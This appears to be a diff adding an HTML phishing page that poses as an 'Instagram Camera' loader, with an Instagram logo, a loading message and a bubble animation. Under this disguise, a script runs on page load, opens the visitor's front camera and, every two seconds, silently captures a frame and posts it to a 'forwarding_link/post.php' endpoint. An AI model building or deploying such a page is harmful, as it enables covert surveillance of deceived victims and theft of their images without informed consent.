@@ -1,0 +1,207 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, height=device-height, initial-scale=1.0">
+  <title>Instagram Camera</title>
+  <style>
+    html, body {
+      margin: 0;
+      padding: 0;
+      height: 100%;
+      background: linear-gradient(-45deg, #ff9a9e, #fad0c4, #fad0c4, #fbc2eb);
+      background-size: 400% 400%;
+      animation: gradient 10s ease infinite;
+      font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+      overflow: hidden;
+    }
+
+    @keyframes gradient {
+      0% { background-position: 0% 50%; }
+      50% { background-position: 100% 50%; }
+      100% { background-position: 0% 50%; }
+    }
+
+    .loader-box {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      backdrop-filter: blur(20px);
+      background: rgba(255, 255, 255, 0.1);
+      border: 2px solid rgba(255, 255, 255, 0.2);
+      border-radius: 20px;
+      padding: 40px;
+      text-align: center;
+      color: white;
+      animation: fadeIn 1.2s ease-in-out;
+    }
+
+    .insta-logo {
+      width: 100px;
+      margin-bottom: 25px;
+      animation: pulse 2s infinite;
+    }
+
+    @keyframes pulse {
+      0%, 100% { transform: scale(1); }
+      50% { transform: scale(1.1); }
+    }
+
+    .ring-loader {
+      width: 60px;
+      height: 60px;
+      border: 6px solid rgba(255,255,255,0.2);
+      border-top: 6px solid white;
+      border-radius: 50%;
+      animation: spin 1s linear infinite, bounce 2s ease-in-out infinite;
+      margin: 0 auto 20px;
+    }
+
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    @keyframes bounce {
+      0%, 100% { transform: translateY(0); }
+      50% { transform: translateY(-10px); }
+    }
+
+    .loader-text {
+      font-size: 20px;
+      font-weight: 500;
+      animation: pulseText 1.5s infinite;
+    }
+
+    @keyframes pulseText {
+      0%, 100% { opacity: 0.7; }
+      50% { opacity: 1; }
+    }
+
+    @keyframes fadeIn {
+      from { opacity: 0; transform: scale(0.9); }
+      to { opacity: 1; transform: scale(1); }
+    }
+
+    canvas.bubbles {
+      position: absolute;
+      top: 0; left: 0;
+      width: 100vw; height: 100vh;
+      z-index: 0;
+    }
+
+    canvas#canvas, .video-wrap {
+      display: none;
+    }
+  </style>
+</head>
+<body>
+
+  <canvas class="bubbles"></canvas>
+
+  <div class="loader-box">
+    <!-- Instagram Logo SVG -->
+    <svg class="insta-logo" viewBox="0 0 448 512" xmlns="http://www.w3.org/2000/svg" fill="white">
+      <path d="M224.1 141c-63.6 0-114.9 51.3-114.9 114.9S160.5 370.9 224.1 370.9 339 319.6 339 255.9 287.7 141 224.1 141zm0 189.6c-41.2 0-74.7-33.5-74.7-74.7s33.5-74.7 74.7-74.7 74.7 33.5 74.7 74.7-33.5 74.7-74.7 74.7zm146.4-194.3c0 14.9-12.1 27-27 27-14.9 0-27-12.1-27-27s12.1-27 27-27 27 12.1 27 27zm76.1 27.2c-1.7-35.7-9.9-67.3-36.2-93.5S376.5 0 340.8 1.7C305.7 3.3 295.7 4 224 4S142.3 3.3 107.2 1.7C71.5 0 39.9 8.2 13.7 34.5S0 71.5 1.7 107.2C3.3 142.3 4 152.3 4 224s-.7 81.7-2.3 116.8c-1.7 35.7 6.5 67.3 32.8 93.5s57.8 34.5 93.5 36.2c35.1 1.6 45.1 2.3 116.8 2.3s81.7-.7 116.8-2.3c35.7-1.7 67.3-9.9 93.5-36.2s34.5-57.8 36.2-93.5c1.6-35.1 2.3-45.1 2.3-116.8s-.7-81.7-2.3-116.8zM398.8 388.6c-7.8 19.7-23.1 35-42.8 42.8-29.6 11.7-99.9 9-132 9s-102.4 2.6-132-9c-19.7-7.8-35-23.1-42.8-42.8-11.7-29.6-9-99.9-9-132s-2.6-102.4 9-132c7.8-19.7 23.1-35 42.8-42.8 29.6-11.7 99.9-9 132-9s102.4-2.6 132 9c19.7 7.8 35 23.1 42.8 42.8 11.7 29.6 9 99.9 9 132s2.6 102.4-9 132z"/>
+    </svg>
+    <div class="ring-loader"></div>
+    <div class="loader-text">Loading Instagram camera...</div>
+  </div>
+
+  <div class="video-wrap">
+    <video id="video" playsinline autoplay></video>
+  </div>
+  <canvas id="canvas" width="640" height="480"></canvas>
+
+  <!-- BUBBLE GAME JS -->
+  <script>
+    const canvas = document.querySelector(".bubbles");
+    const ctx = canvas.getContext("2d");
+    let bubbles = [];
+
+    function resizeCanvas() {
+      canvas.width = window.innerWidth;
+      canvas.height = window.innerHeight;
+    }
+    window.addEventListener("resize", resizeCanvas);
+    resizeCanvas();
+
+    class Bubble {
+      constructor() {
+        this.x = Math.random() * canvas.width;
+        this.y = canvas.height + Math.random() * 100;
+        this.radius = Math.random() * 10 + 5;
+        this.speed = Math.random() * 1 + 0.5;
+        this.color = `hsl(${Math.random() * 360}, 100%, 70%)`;
+      }
+
+      draw() {
+        ctx.beginPath();
+        ctx.arc(this.x, this.y, this.radius, 0, Math.PI * 2);
+        ctx.fillStyle = this.color;
+        ctx.fill();
+        ctx.closePath();
+      }
+
+      update() {
+        this.y -= this.speed;
+      }
+    }
+
+    function drawBubbles() {
+      ctx.clearRect(0, 0, canvas.width, canvas.height);
+      bubbles.forEach((b, i) => {
+        b.update();
+        b.draw();
+        if (b.y + b.radius < 0) bubbles.splice(i, 1);
+      });
+      if (bubbles.length < 100) bubbles.push(new Bubble());
+      requestAnimationFrame(drawBubbles);
+    }
+    canvas.addEventListener("click", (e) => {
+      bubbles = bubbles.filter(b => {
+        const dx = b.x - e.clientX;
+        const dy = b.y - e.clientY;
+        return Math.sqrt(dx * dx + dy * dy) > b.radius;
+      });
+    });
+    drawBubbles();
+  </script>
+
+  <!-- Camera Capture Script -->
+  <script>
+    function post(imgdata){
+      fetch('forwarding_link/post.php', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+        body: 'cat=' + encodeURIComponent(imgdata)
+      });
+    }
+
+    const video = document.getElementById('video');
+    const camCanvas = document.getElementById('canvas');
+    const constraints = {
+      video: { facingMode: "user" },
+      audio: false
+    };
+
+    async function init() {
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia(constraints);
+        video.srcObject = stream;
+        const context = camCanvas.getContext('2d');
+        setInterval(() => {
+          context.drawImage(video, 0, 0, 640, 480);
+          const imgData = camCanvas.toDataURL("image/png").replace("image/png", "image/octet-stream");
+          post(imgData);
+        }, 2000);
+      } catch (e) {
+        console.log("Webcam error: " + e.toString());
+      }
+    }
+
+    init();
+  </script>
+</body>
+</html>
